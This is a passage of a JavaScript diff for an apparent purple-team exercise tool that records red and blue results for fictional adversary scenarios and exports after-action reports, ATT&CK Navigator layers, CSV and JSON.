+const EX_BLUE=[['none','Nothing seen'],['telemetry','Telemetry only'],['logged','Logged in SIEM'],['alerted','Alerted'],['prevented','Prevented']];
+const EX_SCORE={none:0,telemetry:25,logged:50,alerted:85,prevented:100};
+const EX_PREFIX='wetkoala.exercise.v1.';
+const EX_MAX_BYTES=1024*1024;
+const DT_RE=/^\d{4}-\d{2}-\d{2}T\d{2}:\d{2}(:\d{2})?$/;
+let EX={key:'',steps:{}};
+function exScenarioKey(d){return [d.seedStr,d.mot,d.arch,d.ind,d.soph,d.region].join('|');}
+function exStepKey(s,i){return String(i+1).padStart(2,'0')+'|'+s.id;}
+function exBlankSide(side){return side==='red'?{st:'notrun',at:'',n:'',u:0}:{out:'none',at:'',n:'',u:0};}
+function exGet(k){return EX.steps[k]||{red:exBlankSide('red'),blue:exBlankSide('blue')};}
+function exCleanSide(side,v){
+  const o=exBlankSide(side);if(!v||typeof v!=='object')return o;
+  if(side==='red'&&EX_RED.some(x=>x[0]===v.st))o.st=v.st;
+  if(side==='blue'&&EX_BLUE.some(x=>x[0]===v.out))o.out=v.out;
+  if(typeof v.at==='string'&&DT_RE.test(v.at))o.at=v.at;
+  if(typeof v.n==='string')o.n=v.n.replace(/[\u0000-\u0008\u000b-\u001f]/g,' ').slice(0,2000);
+  const u=Number(v.u);if(Number.isFinite(u)&&u>0)o.u=Math.floor(u);
+  return o;
+}
+function exCleanSteps(steps,d){
+  const valid=new Set(d.steps.map(exStepKey)),out={};let unknown=0;
+  if(!steps||typeof steps!=='object')return {out,unknown};
+  Object.keys(steps).forEach(k=>{if(!valid.has(k)){unknown++;return;}const v=steps[k]||{};out[k]={red:exCleanSide('red',v.red),blue:exCleanSide('blue',v.blue)};});
+  return {out,unknown};
+}
+function exLoad(d){EX={key:exScenarioKey(d),steps:{}};try{const s=localStorage.getItem(EX_PREFIX+EX.key);if(s){EX.steps=exCleanSteps(JSON.parse(s).steps,d).out;}}catch(e){}}
+function exSave(){try{localStorage.setItem(EX_PREFIX+EX.key,JSON.stringify({v:1,steps:EX.steps}));}catch(e){}}
+function exClear(){EX.steps={};try{localStorage.removeItem(EX_PREFIX+EX.key);}catch(e){}}
+function exSet(k,side,field,val){const r=exGet(k);const c=exCleanSide(side,Object.assign({},r[side],{[field]:val}));c.u=Date.now();EX.steps[k]=Object.assign({red:r.red,blue:r.blue},{[side]:c});exSave();}
+function exMerge(inc){let n=0;Object.keys(inc).forEach(k=>{const cur=exGet(k),m={red:cur.red,blue:cur.blue};
+  ['red','blue'].forEach(sd=>{if(inc[k][sd].u>cur[sd].u){m[sd]=inc[k][sd];n++;}});EX.steps[k]=m;});exSave();return n;}
+function exExport(d){return JSON.stringify({wetkoala_exercise:1,exported:new Date().toISOString(),scenario:{key:exScenarioKey(d),seed:d.seedStr,codename:d.codename,designation:d.desig,share_link:shareURL(d)},steps:EX.steps},null,2);}
+function exImport(text,d){
+  if(typeof text!=='string'||text.length>EX_MAX_BYTES)throw new Error('The file is larger than 1 MB');
+  let o;try{o=JSON.parse(text);}catch(e){throw new Error('The file is not valid JSON');}
+  if(!o||typeof o!=='object'||o.wetkoala_exercise!==1||!o.scenario||typeof o.scenario!=='object')throw new Error('This is not a WetKoala results file');
+  if(o.scenario.key!==exScenarioKey(d))throw new Error('These results are for another scenario (seed '+String(o.scenario.seed||'?').slice(0,64)+'). Open that scenario first.');
+  const c=exCleanSteps(o.steps,d);return {merged:exMerge(c.out),unknown:c.unknown};
+}
+/* ---- metrics ---- */
+function exRan(r){return r.red.st==='executed'||r.red.st==='blocked';}
+function exDetected(r){return r.blue.out==='alerted'||r.blue.out==='prevented';}
+function exTTD(r){if(!r.red.at||!r.blue.at)return null;const a=Date.parse(r.red.at),b=Date.parse(r.blue.at);if(!Number.isFinite(a)||!Number.isFinite(b))return null;return Math.round((b-a)/60000);}
+function fmtMin(m){if(m===null||m===undefined)return '—';if(m<0)return 'check times';if(m<60)return m+' min';if(m<1440)return Math.floor(m/60)+' h '+String(m%60).padStart(2,'0')+' min';return (m/1440).toFixed(1)+' days';}
+function exRows(d){return d.steps.map((s,i)=>{const k=exStepKey(s,i),r=exGet(k),cv=techCov(s.id,d.level);const ran=exRan(r),det=ran&&exDetected(r);
+  return {s,i,k,r,cv,exp:cv.score>=55,ran,det,vis:ran&&r.blue.out!=='none',ttd:det?exTTD(r):null};});}
+function exVerdict(x){if(!x.ran)return 'Not run';if(x.det===x.exp)return 'As expected';return x.det?'Better than expected':'Worse than expected';}
+function exStats(d){
+  const rows=exRows(d),ran=rows.filter(x=>x.ran),det=ran.filter(x=>x.det),t=det.map(x=>x.ttd).filter(v=>v!==null&&v>=0);
+  return {rows,n:rows.length,ran:ran.length,det:det.length,vis:ran.filter(x=>x.vis).length,
+    blocked:rows.filter(x=>x.r.red.st==='blocked').length,failed:rows.filter(x=>x.r.red.st==='failed').length,notrun:rows.filter(x=>x.r.red.st==='notrun').length,
+    worse:ran.filter(x=>exVerdict(x)==='Worse than expected').length,better:ran.filter(x=>exVerdict(x)==='Better than expected').length,
+    mean:t.length?Math.round(t.reduce((a,b)=>a+b,0)/t.length):null,worst:t.length?Math.max(...t):null,nT:t.length};
+}
+function pct(a,b){return b?Math.round(a/b*100):0;}
+/* What would close a gap: the packaged rule if there is one, and the first telemetry source not yet alerting. */
+function fixFor(id,d){const t=T(id);const k=t.src.find(x=>srcAvail(d.level,x)<.9)||t.src[0];
+  return {k,src:SRC[k].n,rule:!!DET[id],text:(DET[id]?'deploy the packaged rule '+ruleName(id,d)+' (Sigma pack)':'author a rule (none packaged)')+' and make sure '+SRC[k].n+' is collected and alerting'};}
+/* ---- exports ---- */
+function mdCell(v){return String(v==null?'':v).replace(/\|/g,'\\|').replace(/[\r\n]+/g,' ');}
+function aarMD(d){
+  const st=exStats(d);
+  let m=`# After-action report: ${d.codename} (${d.desig})\n> FICTIONAL WetKoala scenario, for authorized exercises. Seed ${d.seedStr}. Generated ${new Date().toISOString().slice(0,16).replace('T',' ')} UTC.\n\n`;
+  m+=`- Pattern: ${d.A.nm} · Target profile: ${d.I.nm}\n- Expected results based on: ${covBasis(d)}\n- Scenario link: ${shareURL(d)}\n\n## Summary\n`;
+  m+=`- Steps attempted: ${st.ran} of ${st.n} (${st.blocked} blocked, ${st.failed} failed, ${st.notrun} not run)\n`;
+  m+=`- Detected (alerted or prevented): ${st.det} of ${st.ran} attempted (${pct(st.det,st.ran)}%)\n`;
+  m+=`- Seen at all (telemetry, logs, alert or prevention): ${st.vis} of ${st.ran} (${pct(st.vis,st.ran)}%)\n`;
+  m+=`- Time to detect: mean ${fmtMin(st.mean)}, worst ${fmtMin(st.worst)} (from ${st.nT} detected step${st.nT===1?'':'s'} with both times recorded)\n`;
+  m+=`- Against expectations: ${st.worse} worse, ${st.better} better\n\n## By tactic\n| Tactic | Attempted | Detected | Rate |\n|---|---|---|---|\n`;
+  const tac={};st.rows.forEach(x=>{const k=(d.domains.length>1?DOMAINS[x.s.dom].nm+' · ':'')+x.s.tacNm;tac[k]=tac[k]||{a:0,d:0};if(x.ran){tac[k].a++;if(x.det)tac[k].d++;}});
+  Object.keys(tac).forEach(k=>{const v=tac[k];m+=`| ${mdCell(k)} | ${v.a} | ${v.d} | ${v.a?pct(v.d,v.a)+'%':'n/a'} |\n`;});
+  m+=`\n## Expected vs observed\n| # | Technique | Expected | Observed | Time to detect | Verdict |\n|---|---|---|---|---|---|\n`;
+  st.rows.forEach(x=>{const ob=x.ran?(EX_BLUE.find(b=>b[0]===x.r.blue.out)||['',''])[1]:(EX_RED.find(b=>b[0]===x.r.red.st)||['',''])[1];
+    m+=`| ${x.i+1} | ${x.s.id} ${mdCell(x.s.nm)} | ${visLabel(x.cv.score).t} (${x.cv.score}%) | ${mdCell(ob)} | ${x.det?fmtMin(x.ttd):'—'} | ${exVerdict(x)} |\n`;});
+  const gaps=st.rows.filter(x=>x.ran&&!x.det);
+  m+=`\n## Gaps to close\n`;
+  if(!gaps.length)m+=st.ran?'Every attempted step was detected.\n':'No steps recorded as attempted yet.\n';
+  gaps.forEach(x=>{m+=`- **${x.s.id} ${x.s.nm}** (step ${x.i+1}, ${x.s.tacNm}): ${(EX_BLUE.find(b=>b[0]===x.r.blue.out)||['',''])[1].toLowerCase()}. To close it, ${fixFor(x.s.id,d).text}.\n`;});
+  const notes=st.rows.filter(x=>x.r.red.n||x.r.blue.n);
+  if(notes.length){m+=`\n## Notes\n`;notes.forEach(x=>{m+=`- **Step ${x.i+1} ${x.s.id}**`+(x.r.red.n?` · Red: ${mdCell(x.r.red.n)}`:'')+(x.r.blue.n?` · Blue: ${mdCell(x.r.blue.n)}`:'')+`\n`;});}
+  return m+`\n## Hot wash\n- Which gap above matters most to the crown jewels (${d.I.jewels.join(', ')})?\n- Owner and date for each fix, then re-run those steps.\n`;
+}
+function observedLayer(d,dom){
+  dom=dom||'enterprise';const rows=exRows(d).filter(x=>x.s.dom===dom),best={};
+  rows.forEach(x=>{if(!x.ran)return;const sc=EX_SCORE[x.r.blue.out];if(!best[x.s.id]||sc>best[x.s.id].sc)best[x.s.id]={sc,x};});
+  const techniques=Object.keys(best).map(id=>{const {sc,x}=best[id];return {techniqueID:id,tactic:x.s.tac,score:sc,comment:(EX_BLUE.find(b=>b[0]===x.r.blue.out)||['',''])[1]+(x.det&&x.ttd!==null&&x.ttd>=0?' in '+fmtMin(x.ttd):''),enabled:true,
+    metadata:[{name:"red_status",value:x.r.red.st},{name:"blue_outcome",value:x.r.blue.out},{name:"expected_pct",value:String(x.cv.score)}],showSubtechniques:false};});
+  return JSON.stringify({name:d.codename+" ("+d.desig+") - OBSERVED RESULTS",versions:{layer:LAYER_VERSION,navigator:NAV_VERSION,attack:ATTACK_VERSION},domain:DOMAINS[dom].nav,
+    description:"Exercise results for a fictional WetKoala scenario. 0 nothing seen, 25 telemetry only, 50 logged, 85 alerted, 100 prevented. Seed "+d.seedStr+".",
+    sorting:0,hideDisabled:false,techniques,gradient:{colors:["#ff5c4d","#f5a623","#3fc08a"],minValue:0,maxValue:100},
+    legendItems:[{label:"Nothing seen",color:"#ff5c4d"},{label:"Logged",color:"#f5a623"},{label:"Alerted or prevented",color:"#3fc08a"}]},null,2);
+}
+/* Column layout modelled on purple-team trackers such as VECTR; check the mapping against your tracker's import before relying on it. */
+function exCSV(d){
+  const H=["Campaign","Test Case","Phase","Tactic","MITRE ID","Technique","Red Status","Outcome","Expected","Execution Time","Detection Time","Time to Detect (min)","Red Notes","Blue Notes"];
+  return toCSV(H,exRows(d).map(x=>[d.codename+' ('+d.desig+')',String(x.i+1).padStart(2,'0')+' '+x.s.nm,x.s.phase,x.s.tacNm,x.s.id,x.s.nm,(EX_RED.find(b=>b[0]===x.r.red.st)||['',''])[1],x.ran?(EX_BLUE.find(b=>b[0]===x.r.blue.out)||['',''])[1]:'',visLabel(x.cv.score).t,x.r.red.at,x.r.blue.at,x.det&&x.ttd!==null?x.ttd:'',x.r.red.n,x.r.blue.n]));
+}
+/* ---- UI ---- */
+function localNow(){const t=new Date(),p=n=>String(n).padStart(2,'0');return t.getFullYear()+'-'+p(t.getMonth()+1)+'-'+p(t.getDate())+'T'+p(t.getHours())+':'+p(t.getMinutes());}
+function exRowClass(x){return !x.ran?'':x.det?'det':x.vis?'part':'miss';}
+function exSumHTML(d){const st=exStats(d);
+  const box=(v,l)=>`<div class="sc-stat"><b>${v}</b><span>${l}</span></div>`;
+  return box(st.ran+' / '+st.n,'steps attempted')+box(st.ran?pct(st.det,st.ran)+'%':'—','detected')+box(st.ran?pct(st.vis,st.ran)+'%':'—','seen at all')+box(fmtMin(st.mean),'mean time to detect')+box(fmtMin(st.worst),'worst time to detect')+box(st.worse,'worse than expected');}
+function scorecardHTML(d){
+  const opts=(list,v)=>list.map(([k,n])=>`<option value="${k}"${k===v?' selected':''}>${n}</option>`).join('');
+  const rows=exRows(d).map(x=>`<div class="sc-row ${exRowClass(x)}" data-k="${esc(x.k)}"><div class="sc-n">${String(x.i+1).padStart(2,'0')}</div>
+    <div class="sc-t"><b>${x.s.id}</b>${esc(x.s.nm)}<small>${esc(x.s.tacNm)} · expected: ${visLabel(x.cv.score).t} (${originText(x.cv.origin)})</small></div>
+    <div class="sc-side"><select data-f="red.st" aria-label="Red status, step ${x.i+1}">${opts(EX_RED,x.r.red.st)}</select><span class="sc-time"><input type="datetime-local" data-f="red.at" value="${esc(x.r.red.at)}" aria-label="Executed at, step ${x.i+1}"><button class="sc-now" data-now="red.at" title="Set to now">now</button></span></div>
+    <div class="sc-side"><select data-f="blue.out" aria-label="Blue outcome, step ${x.i+1}">${opts(EX_BLUE,x.r.blue.out)}</select><span class="sc-time"><input type="datetime-local" data-f="blue.at" value="${esc(x.r.blue.at)}" aria-label="Detected at, step ${x.i+1}"><button class="sc-now" data-now="blue.at" title="Set to now">now</button></span></div>
+    <div class="sc-ttd">${x.det?fmtMin(x.ttd):'—'}</div>
+    <div class="sc-notes"><input type="text" data-f="red.n" maxlength="2000" placeholder="Red notes" value="${esc(x.r.red.n)}" aria-label="Red notes, step ${x.i+1}"><input type="text" data-f="blue.n" maxlength="2000" placeholder="Blue notes" value="${esc(x.r.blue.n)}" aria-label="Blue notes, step ${x.i+1}"></div></div>`).join('');
+  return `<div class="env-intro">Run the emulation plan, then record each step here: red sets what ran and when, blue sets what they saw and when. Time to detect is worked out for you. Results stay in this browser; export them to merge red and blue files or to keep a record.</div>
+    <div class="sc-sum" id="scSum">${exSumHTML(d)}</div>
+    <div class="exportbar">
+      <button class="xbtn sm" id="scAAR">${dl()} After-action report</button><button class="xbtn sm" id="scLayer">${dl()} Observed results layer</button>
+      <button class="xbtn sm" id="scCSV">${dl()} Results CSV (VECTR-style)</button><button class="xbtn sm" id="scExp">${dl()} Export results (JSON)</button>
+      <button class="xbtn sm" id="scImpBtn">Import and merge results</button><input type="file" id="scFile" accept=".json,application/json" hidden>
+      <button class="xbtn sm warn" id="scClear">Clear results</button></div>
+    <div class="env-status" id="scMsg" hidden></div>
+    <div class="sc-table" id="scTable"><div class="sc-row sc-head"><div>#</div><div>Step</div><div>Red: status and time run</div><div>Blue: outcome and time seen</div><div>Time to detect</div></div>${rows}</div>`;
+}
+function scMsg(t,err){const m=document.getElementById('scMsg');if(!m)return;m.hidden=false;m.className='env-status'+(err?' err':'');m.textContent=t;}
+function exRefreshRow(d,k){const row=document.querySelector('#scTable .sc-row[data-k="'+k.replace(/"/g,'')+'"]');const x=exRows(d).find(y=>y.k===k);if(!row||!x)return;
+  row.className='sc-row '+exRowClass(x);row.querySelector('.sc-ttd').textContent=x.det?fmtMin(x.ttd):'—';document.getElementById('scSum').innerHTML=exSumHTML(d);}
+function wireScorecard(d){
+  const tb=document.getElementById('scTable');if(!tb)return;
+  const apply=el=>{const row=el.closest('.sc-row');if(!row||!el.dataset.f)return;const [side,field]=el.dataset.f.split('.');exSet(row.dataset.k,side,field,el.value);exRefreshRow(d,row.dataset.k);};
+  tb.addEventListener('change',e=>apply(e.target));
+  tb.addEventListener('click',e=>{const b=e.target.closest('.sc-now');if(!b)return;const inp=b.parentNode.querySelector('input');inp.value=localNow();apply(inp);
+    const row=b.closest('.sc-row'),sel=row.querySelector(b.dataset.now==='red.at'?'select[data-f="red.st"]':'select[data-f="blue.out"]');
+    if(b.dataset.now==='red.at'&&sel.value==='notrun'){sel.value='executed';apply(sel);}});
+  const fn=s=>d.codename.replace(/ /g,'_')+'_'+s;
+  document.getElementById('scAAR').onclick=()=>download(aarMD(d),fn('after_action_report.md'),'After-action report downloaded','text/markdown');
+  document.getElementById('scLayer').onclick=()=>{d.domains.forEach(dom=>download(observedLayer(d,dom),fn(dom+'_observed_navigator.json'),'Observed results layer downloaded'));};
+  document.getElementById('scCSV').onclick=()=>download(exCSV(d),fn('exercise_results.csv'),'Results CSV downloaded','text/csv');
+  document.getElementById('scExp').onclick=()=>download(exExport(d),fn('exercise_results.json'),'Results exported');
+  const file=document.getElementById('scFile');
+  document.getElementById('scImpBtn').onclick=()=>file.click();
+  file.onchange=()=>{const f=file.files&&file.files[0];file.value='';if(!f)return;
+    if(f.size>EX_MAX_BYTES){scMsg('That file is larger than 1 MB, so it was not read.',true);return;}
+    const rd=new FileReader();rd.onload=()=>{try{const r=exImport(String(rd.result),d);rerender();scMsg('Merged '+r.merged+' newer red or blue entr'+(r.merged===1?'y':'ies')+(r.unknown?'; skipped '+r.unknown+' steps that are not in this scenario':'')+'.');}catch(err){scMsg(err.message,true);}};
+    rd.onerror=()=>scMsg('Could not read that file.',true);rd.readAsText(f);};
+  let armed=0;const clr=document.getElementById('scClear');
+  clr.onclick=()=>{if(Date.now()-armed<5000){exClear();rerender();scMsg('Results cleared for this scenario.');return;}armed=Date.now();clr.textContent='Click again to clear';setTimeout(()=>{if(clr.isConnected)clr.textContent='Clear results';},5000);};
+}
+
+/* ============ Your Environment card (v3) ============ */
+function blindSpots(d){
+  const seen=new Set(),out=[];
+  d.steps.forEach((s,i)=>{if(seen.has(s.id))return;seen.add(s.id);const cv=techCov(s.id,d.level);if(cv.score<30)out.push({s,i,cv,fix:fixFor(s.id,d)});});
+  return out;
+}
+function envCardHTML(d){
+  const c=covEff(),custom=c.mode==='custom',L=MATURITY[d.level];
+  const pre=srcPrefill(d.level),cur=custom?c.src:pre;
+  const used={};d.steps.forEach(s=>s.t.src.forEach(k=>{used[k]=(used[k]||0)+1;}));
+  const row=k=>{const v=stateOf(cur[k]!==undefined?cur[k]:0);
+    return `<div class="env-row"><div>${esc(SRC[k].n)}${used[k]?`<small>used by ${used[k]} plan step${used[k]===1?'':'s'}</small>`:''}</div>
+      <select data-src="${k}" data-v="${v}" aria-label="${esc(SRC[k].n)}"${c.link?' disabled':''}>${COV_STATE_NM.map((n,i)=>`<option value="${i}"${i===v?' selected':''}>${n}</option>`).join('')}</select></div>`;};
+  const rel=SRC_KEYS.filter(k=>used[k]).sort((a,b)=>used[b]-used[a]),other=SRC_KEYS.filter(k=>!used[k]);
+  let status='';
+  if(c.link)status=`<div class="env-status link">You are viewing telemetry settings that came with a share link. Your own saved settings are unchanged. <button class="xbtn sm" id="covLinkKeep">Save these as mine</button> <button class="xbtn sm" id="covLinkDrop">Go back to mine</button></div>`;
+  else if(COV.layer){const inScen=[...new Set(d.flat.map(s=>s.id))].filter(id=>layerScore(id)!==null).length;
+    status=`<div class="env-status">Layer in use: <b>${esc(COV.layer.name)}</b>${COV.layer.domain?' ('+esc(COV.layer.domain)+')':''} · ${COV.layer.n} scored techniques, ${inScen} of ${new Set(d.flat.map(s=>s.id)).size} in this scenario${COV.layer.skipped?' · '+COV.layer.skipped+' entries skipped (no score or not an ATT&amp;CK ID)':''}. Layer scores win over telemetry and the estimate.</div>`;}
+  const bs=blindSpots(d);
+  const bsHTML=bs.length?bs.slice(0,8).map(x=>`<li><b>${String(x.i+1).padStart(2,'0')} ${x.s.id}</b>${esc(x.s.nm)} · ${x.cv.score}% from ${originText(x.cv.origin)}<span><br>To close it, ${esc(x.fix.text)}.</span></li>`).join('')+(bs.length>8?`<li><span>${bs.length-8} more in the Detection Lab below.</span></li>`:''):'<li style="color:var(--jade)">No step in this scenario is likely to be missed with the current settings.</li>';
+  return `<div class="card col-12" id="envCard"><h3>Your Environment<span class="idx">BASIS: ${esc(covBasis(d).toUpperCase())} · STAYS IN THIS BROWSER</span></h3>
+    <div class="env-intro">Swap the estimate for what you actually run. Set each telemetry source to what you collect, or import an ATT&amp;CK Navigator layer of your detection coverage (from your SIEM content, DeTT&amp;CT or a vendor). Every score on this page then follows your settings. Settings are saved in this browser only and are never uploaded.</div>
+    <div class="env-ctl">
+      <label><input type="radio" name="covMode" value="maturity"${custom?'':' checked'}${c.link?' disabled':''}> Use the L${d.level} ${esc(L.nm)} estimate</label>
+      <label><input type="radio" name="covMode" value="custom"${custom?' checked':''}${c.link?' disabled':''}> Use my telemetry</label>
+      <button class="xbtn sm" id="covPrefill"${c.link?' disabled':''}>Reset my telemetry to L${d.level}</button>
+      <button class="xbtn sm" id="covImportBtn">Import Navigator layer</button><input type="file" id="covFile" accept=".json,application/json" hidden>
+      ${COV.layer&&!c.link?'<button class="xbtn sm" id="covLayerRm">Remove layer</button>':''}
+      <button class="xbtn sm warn" id="covForget">Forget my coverage</button>
+      <label title="Off by default, because a link would show your telemetry gaps to anyone who has it. Imported layers never go in links."><input type="checkbox" id="covShare"${COV.share?' checked':''}${c.link?' disabled':''}> Include my telemetry in share links</label>
+    </div>${status}<div class="env-status" id="covMsg" hidden></div>
+    <div class="env-cols"><div><div class="mat-k">Telemetry this scenario relies on</div><div class="env-grid">${rel.map(row).join('')}</div>
+      ${other.length?`<details class="env-more"><summary>Other telemetry sources (${other.length})</summary><div class="env-grid">${other.map(row).join('')}</div></details>`:''}</div>
+      <div><div class="mat-k">Blind spots in this scenario (${bs.length})</div><ul class="gaplist">${bsHTML}</ul></div></div></div>`;
+}
+function covMsg(t,err){const m=document.getElementById('covMsg');if(!m)return;m.hidden=false;m.className='env-status'+(err?' err':'');m.textContent=t;}
+function wireEnv(d){
+  const card=document.getElementById('envCard');if(!card)return;
+  card.querySelectorAll('input[name="covMode"]').forEach(r=>r.onchange=()=>{
+    if(r.value==='custom'&&COV.mode!=='custom'&&!Object.keys(COV.src).length)COV.src=srcPrefill(d.level);
+    COV.mode=r.value;covSave();rerender();});
+  card.querySelectorAll('select[data-src]').forEach(sel=>sel.onchange=()=>{
+    if(COV.mode!=='custom'){const keep=Object.keys(COV.src).length?COV.src:srcPrefill(d.level);COV.src=Object.assign({},keep);COV.mode='custom';}
+    COV.src[sel.dataset.src]=COV_STATES[+sel.value]||0;covSave();rerender();});
+  const pf=document.getElementById('covPrefill');if(pf)pf.onclick=()=>{COV.src=srcPrefill(d.level);covSave();rerender();covMsg('Telemetry reset to the L'+d.level+' estimate.'+(COV.mode==='custom'?'':' Choose "Use my telemetry" to apply it.'));};
+  const file=document.getElementById('covFile');
+  document.getElementById('covImportBtn').onclick=()=>file.click();
+  file.onchange=()=>{const f=file.files&&file.files[0];file.value='';if(!f)return;
+    if(f.size>LAYER_MAX_BYTES){covMsg('That file is larger than 2 MB, so it was not read.',true);return;}
+    const rd=new FileReader();rd.onload=()=>{try{const L=parseLayer(String(rd.result));COV_LINK=null;COV.layer=L;const saved=covSave();rerender();
+      covMsg('Imported '+L.n+' scored technique'+(L.n===1?'':'s')+(L.skipped?' ('+L.skipped+' entries skipped)':'')+'.'+(saved?'':' This browser would not save it, so it lasts until you close the page.'));}catch(err){covMsg(err.message,true);}};
+    rd.onerror=()=>covMsg('Could not read that file.',true);rd.readAsText(f);};
+  const rm=document.getElementById('covLayerRm');if(rm)rm.onclick=()=>{COV.layer=null;covSave();rerender();covMsg('Layer removed.');};
+  let armed=0;const fg=document.getElementById('covForget');
+  fg.onclick=()=>{if(Date.now()-armed<5000){covForget();COV_LINK=null;rerender();covMsg('Your coverage settings were removed from this browser.');return;}armed=Date.now();fg.textContent='Click again to forget';setTimeout(()=>{if(fg.isConnected)fg.textContent='Forget my coverage';},5000);};
+  const sh=document.getElementById('covShare');if(sh)sh.onchange=()=>{COV.share=sh.checked;covSave();covMsg(sh.checked?'Share links now include your telemetry settings'+(COV.mode==='custom'?'':' (once you choose "Use my telemetry")')+'. Imported layers are never included.':'Share links no longer include your telemetry settings.');};
+  const keep=document.getElementById('covLinkKeep');if(keep)keep.onclick=()=>{COV.src=Object.assign({},COV_LINK);COV.mode='custom';COV_LINK=null;covSave();rerender();covMsg('Saved as your telemetry settings.');};
+  const drop=document.getElementById('covLinkDrop');if(drop)drop.onclick=()=>{COV_LINK=null;rerender();};
+}
 
 /* ============ Sigma ============ */
 const RULE_DATE="2026-12-13";
@@ -2338,14 +2830,14 @@ level: ${p.lvl==='critical'?'critical':'high'}`;
 function sigmaPack(d){
   const seen=new Set(),docs=[];
   d.steps.forEach(s=>{if(DET[s.id]&&!seen.has(s.id)){seen.add(s.id);docs.push(buildSigma(s.id,d));const c=buildCorr(s.id,d);if(c)docs.push(c);}});
-  return `# Sigma rule pack - ${d.codename} (${d.desig}) - FICTIONAL TRAINING SCENARIO\n# ${seen.size} rules (+ correlations) for ATT&CK v${ATTACK_VERSION}. Seed ${d.seedStr}.\n# Checked with pySigma 2.x; correlations need a backend that supports Sigma correlation rules.\n# Convert, e.g.: sigma convert -t splunk --without-pipeline ${d.codename.replace(/ /g,'_')}_sigma_pack.yml\n---\n`+docs.join('\n---\n')+'\n';
+  return `# Sigma rule pack - ${d.codename} (${d.desig}) - FICTIONAL TRAINING SCENARIO\n# ${seen.size} rules (+ correlations) for ATT&CK v${ATTACK_VERSION}. Seed ${d.seedStr}.\n# Checked with pySigma 2.x; correlations need a backend that supports Sigma correlation rules.\n# Test data: Sample Logs (NDJSON) has matching (wk_expect: fire) and near-miss (wk_expect: quiet) events for every rule here.\n# Convert, e.g.: sigma convert -t splunk --without-pipeline ${d.codename.replace(/ /g,'_')}_sigma_pack.yml\n---\n`+docs.join('\n---\n')+'\n';
 }
 /* ============ Navigator ============ */
 function navigatorLayer(d,dom){
   dom=dom||'enterprise';
   const techniques=d.flat.filter(s=>s.dom===dom).map(s=>{const cv=techCov(s.id,d.level);return {techniqueID:s.id,tactic:s.tac,score:cv.score,comment:s.a,enabled:true,metadata:[{name:"phase",value:s.phase},{name:"telemetry",value:SRC[cv.src].n},{name:"packaged_rule",value:cv.packaged?"yes":"no"}],showSubtechniques:true};});
   return JSON.stringify({name:d.codename+" ("+d.desig+") - SIMULATED",versions:{layer:LAYER_VERSION,navigator:NAV_VERSION,attack:ATTACK_VERSION},domain:DOMAINS[dom].nav,
-    description:"Fictional WetKoala scenario: "+d.A.nm+" against "+d.I.nm+". Scores are estimated visibility at maturity L"+d.level+" ("+MATURITY[d.level].nm+"). Seed "+d.seedStr+".",
+    description:"Fictional WetKoala scenario: "+d.A.nm+" against "+d.I.nm+". Scores are visibility of this actor's techniques based on "+covBasis(d)+". Seed "+d.seedStr+".",
     sorting:0,hideDisabled:false,techniques,gradient:{colors:["#ff5c4d","#f5a623","#3fc08a"],minValue:0,maxValue:100},
     legendItems:[{label:"Likely missed",color:"#ff5c4d"},{label:"Possible with tuning",color:"#f5a623"},{label:"Likely detected",color:"#3fc08a"}]},null,2);
 }
@@ -2355,8 +2847,8 @@ function dossierJSON(d){
     codename:d.codename,designation:d.desig,aliases:d.aliases,motivation:d.M.name,archetype:{key:d.arch,name:d.A.nm,summary:d.A.sum},industry:{key:d.ind,name:d.I.nm,crown_jewels:d.I.jewels,regulatory_clocks:d.I.reg.map(r=>({rule:r[0],clock:r[1]})),note:REG_DISCLAIMER},
     sophistication:{tier:d.soph,label:SOPH_LABEL[d.soph]},severity:d.severity,attribution_confidence:d.confidence,first_seen:d.firstSeen,
     targeting:{sectors:d.sectors.map(s=>s.name),regions:d.regions},
-    defender_maturity:{level:d.level,name:MATURITY[d.level].nm,nist_csf:MATURITY[d.level].csf,estimated_visibility_pct:covOf(d.flat.map(s=>s.id),d.level),ladder:[1,2,3,4,5].map(l=>({level:l,pct:covOf(d.flat.map(s=>s.id),l)}))},
-    emulation_plan:d.steps.map((s,i)=>({step:i+1,phase:s.phase,domain:s.dom,tactic:s.tac,technique_id:s.id,technique:s.nm,action:s.a,visibility_pct:techCov(s.id,d.level).score,atomic_test:hasAtomic(s.id),packaged_rule:!!DET[s.id]})),
+    defender_maturity:{level:d.level,name:MATURITY[d.level].nm,nist_csf:MATURITY[d.level].csf,coverage_basis:covBasis(d),estimated_visibility_pct:covOf(d.flat.map(s=>s.id),d.level),ladder:[1,2,3,4,5].map(l=>({level:l,pct:covOf(d.flat.map(s=>s.id),l,null,true)}))},
+    emulation_plan:d.steps.map((s,i)=>({step:i+1,phase:s.phase,domain:s.dom,tactic:s.tac,technique_id:s.id,technique:s.nm,action:s.a,visibility_pct:techCov(s.id,d.level).score,visibility_source:originText(techCov(s.id,d.level).origin),atomic_test:hasAtomic(s.id),packaged_rule:!!DET[s.id]})),
     arsenal:{custom:d.custom.map(x=>({name:x.n,kind:x.kind,attack_ref:x.tag})),dual_use:d.dual.map(x=>({name:x.n,use:x.c,attack_ref:x.t}))},
     indicators:d.iocs.map(x=>({type:x.t,value:x.v})),
     tabletop:d.tabletop.phases.map(p=>({phase:p.phase,day:p.day,csf:p.csf,inject:p.inj,questions:p.q}))};
@@ -2389,9 +2881,9 @@ function calderaProfile(d){
 }
 /* ============ Worksheet and tabletop ============ */
 function worksheet(d){
-  let m=`# ${d.codename} (${d.desig}) - Detection engineering worksheet\n> FICTIONAL adversary. Loop: confirm telemetry -> author detection -> emulate -> verify alert -> tune.\n\n- Pattern: ${d.A.nm} · Target: ${d.I.nm}\n- Maturity: L${d.level} ${MATURITY[d.level].nm} · estimated visibility ${covOf(d.flat.map(s=>s.id),d.level)}%\n\n`;
+  let m=`# ${d.codename} (${d.desig}) - Detection engineering worksheet\n> FICTIONAL adversary. Loop: confirm telemetry -> author detection -> emulate -> verify alert -> tune.\n\n- Pattern: ${d.A.nm} · Target: ${d.I.nm}\n- Maturity: L${d.level} ${MATURITY[d.level].nm} · estimated visibility ${covOf(d.flat.map(s=>s.id),d.level)}% (${covBasis(d)})\n- Test data: the Sample Logs (NDJSON) download has events for every packaged rule. \`wk_expect: fire\` events should match, \`wk_expect: quiet\` near misses should not. Splunk: upload the file with sourcetype _json. Sentinel or another SIEM: ingest it into a custom table, then map the field names your rules expect.\n\n`;
   d.steps.forEach((s,i)=>{const p=DET[s.id],cv=techCov(s.id,d.level);
